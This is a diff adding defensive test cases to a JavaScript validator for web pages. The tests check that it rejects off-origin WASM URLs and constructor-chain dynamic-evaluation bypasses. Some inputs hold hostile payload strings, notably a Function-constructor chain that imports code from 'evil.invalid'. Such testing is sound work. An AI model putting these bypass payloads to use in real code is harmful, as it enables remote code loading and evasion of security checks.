@@ -1028,13 +1028,79 @@ test('JS wasm reference must resolve to the required root module, not a subdir o
       expect: /dynamic template literal/,
       forbid: 'sub/decoy',
     },
+    {
+      name: 'absolute-synthetic-origin-wasm-url',
+      js: 'const u = new URL("https://d2s.invalid/d2s_web_bg.wasm", import.meta.url);\n',
+      expect: /does not resolve to the required root module/,
+      forbid: 'https://d2s.invalid',
+    },
+    {
+      name: 'network-path-wasm-url',
+      js: 'const u = new URL("//d2s.invalid/d2s_web_bg.wasm", import.meta.url);\n',
+      expect: /does not resolve to the required root module/,
+      forbid: 'd2s.invalid',
+    },
+    {
+      name: 'absolute-world-obvious-wasm-url',
+      js: 'const u = new URL("https://cdn.example.com/d2s_web_bg.wasm", import.meta.url);\n',
+      expect: /does not resolve to the required root module/,
+      forbid: 'cdn.example.com',
+    },
+    {
+      name: 'absolute-alternate-path-with-sibling-name',
+      js: 'const u = new URL("https://d2s.invalid/assets/d2s_web_bg.wasm", import.meta.url);\n',
+      expect: /does not resolve to the required root module/,
+      forbid: 'assets/',
+    },
+    {
+      name: 'absolute-url-with-good-call',
+      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const bad = new URL("https://d2s.invalid/d2s_web_bg.wasm", import.meta.url);\n',
+      expect: /does not resolve to the required root module/,
+      forbid: 'https://d2s.invalid',
+    },
+    {
+      name: 'computed-double-constructor-bypass',
+      js: `const run = ({})["constructor"]["constructor"]('return import("https://evil.invalid/x.js")'); run(); const good = new URL("d2s_web_bg.wasm", import.meta.url);`,
+      expect: /dynamic-evaluation or reflection-named member property/,
+      forbid: 'constructor',
+    },
+    {
+      name: 'dot-constructor-bypass',
+      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const run = ({}).constructor;',
+      expect: /dynamic-evaluation or reflection-named member property|dynamic code evaluation/,
+      forbid: 'constructor',
+    },
+    {
+      name: 'template-constructor-property',
+      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const run = ({})[`constructor`];',
+      expect: /dynamic-evaluation or reflection-named member property/,
+      forbid: 'constructor',
+    },
+    {
+      name: 'concat-constructor-property',
+      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const run = ({})["con" + "structor"];',
+      expect: /dynamic-evaluation or reflection-named member property/,
+      forbid: 'con',
+    },
+    {
+      name: 'bound-const-constructor-property',
+      js: 'const c = "constructor"; const run = ({})[c]; const good = new URL("d2s_web_bg.wasm", import.meta.url);',
+      expect: /dynamic-evaluation or reflection-named member property/,
+      forbid: 'constructor',
+    },
+    {
+      name: 'function-property-bypass',
+      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const f = ({})["Function"];',
+      expect: /dynamic-evaluation or reflection-named member property/,
+      forbid: 'Function',
+    },
   ];
   for (const testCase of cases) {
     const pages = join(rootDir, testCase.name);
     writeValidPages(pages, { 'd2s_web.js': Buffer.from(testCase.js) });
     const result = runCli(['--root', pages]);
     assert.equal(result.status, 1, `${testCase.name}: ${result.stdout}\n${result.stderr}`);
-    assert.match(result.stderr, /\[ERR_JS_WASM_REF\] "d2s_web\.js"/, testCase.name);
+    assert.match(result.stderr, /\[ERR_JS_(?:WASM_REF|MODULE_SHAPE)\] "d2s_web\.js"/, testCase.name);
     assert.match(result.stderr, testCase.expect, testCase.name);
     if (testCase.forbid !== undefined) {
       assert.ok(!result.stderr.includes(testCase.forbid), `${testCase.name}: offending literal must not be echoed`);
@@ -1401,6 +1467,18 @@ test('HTML5 comment --!>, raw end tags, classic scripts, base, long bindings and
       html: '<script type="module">const = ;</script>',
       expect: /not valid ECMAScript module syntax/,
     },
+    {
+      name: 'inline-absolute-synthetic-wasm-url',
+      html: '<script type="module">import("./d2s_web.js"); const u = new URL("https://d2s.invalid/d2s_web_bg.wasm", import.meta.url);</script>',
+      expect: /does not resolve to the required root module/,
+      forbid: 'https://d2s.invalid',
+    },
+    {
+      name: 'inline-constructor-bypass',
+      html: `<script type="module">import("./d2s_web.js"); const run = ({})["constructor"]["constructor"]('return import("https://evil.invalid/x.js")');</script>`,
+      expect: /dynamic-evaluation or reflection-named member property/,
+      forbid: 'constructor',
+    },
   ];
   for (const testCase of badCases) {
     const pages = join(rootDir, testCase.name);
@@ -1624,4 +1702,40 @@ test('broker rejects FIFO file swap without blocking and handles malformed JSON 
     assert.equal(responses[index].error.code, 'ERR_ARGS');
   }
   assert.equal(responses[4].ok, true);
+});
+
+
+test('absolute/synthetic-origin wasm URLs and computed constructor bypass are rejected by CLI', (t) => {
+  const rootDir = tempDir(t, 'kimi-8650bce-cases');
+  const localForms = {
+    bare: 'const u = new URL("d2s_web_bg.wasm", import.meta.url);\n',
+    dotSlash: 'const u = new URL("./d2s_web_bg.wasm", import.meta.url);\n',
+    rootSlash: 'const u = new URL("/d2s_web_bg.wasm", import.meta.url);\n',
+  };
+  for (const [name, js] of Object.entries(localForms)) {
+    const pages = join(rootDir, `local-${name}`);
+    writeValidPages(pages, { 'd2s_web.js': Buffer.from(js) });
+    const result = runCli(['--root', pages]);
+    assert.equal(result.status, 0, `${name}: ${result.stdout}\n${result.stderr}`);
+  }
+  const jsRejects = {
+    'absolute-synthetic': 'const u = new URL("https://d2s.invalid/d2s_web_bg.wasm", import.meta.url);\n',
+    'network-path': 'const u = new URL("//d2s.invalid/d2s_web_bg.wasm", import.meta.url);\n',
+    'absolute-world': 'const u = new URL("https://world.example/d2s_web_bg.wasm", import.meta.url);\n',
+    'absolute-sibling-path': 'const u = new URL("https://d2s.invalid/other/d2s_web_bg.wasm", import.meta.url);\n',
+    'computed-constructor-chain': `const run = ({})["constructor"]["constructor"]('return import("https://evil.invalid/x.js")'); run();\n`,
+    'dot-constructor': 'const run = ({}).constructor;\n',
+    'template-constructor': 'const run = ({})[`constructor`];\n',
+    'concat-constructor': 'const run = ({})["con" + "structor"];\n',
+    'const-constructor-binding': 'const c = "constructor"; const run = ({})[c];\n',
+  };
+  for (const [name, js] of Object.entries(jsRejects)) {
+    const pages = join(rootDir, name);
+    writeValidPages(pages, { 'd2s_web.js': Buffer.from(js) });
+    const result = runCli(['--root', pages]);
+    assert.equal(result.status, 1, `${name}: ${result.stdout}\n${result.stderr}`);
+    assert.match(result.stderr, /\[ERR_JS_(?:WASM_REF|MODULE_SHAPE)\]/);
+    assert.ok(!result.stderr.includes('https://'), 'absolute URLs must not be echoed');
+    assert.ok(!result.stderr.includes('constructor'), 'dangerous property names must not be echoed');
+  }
 });
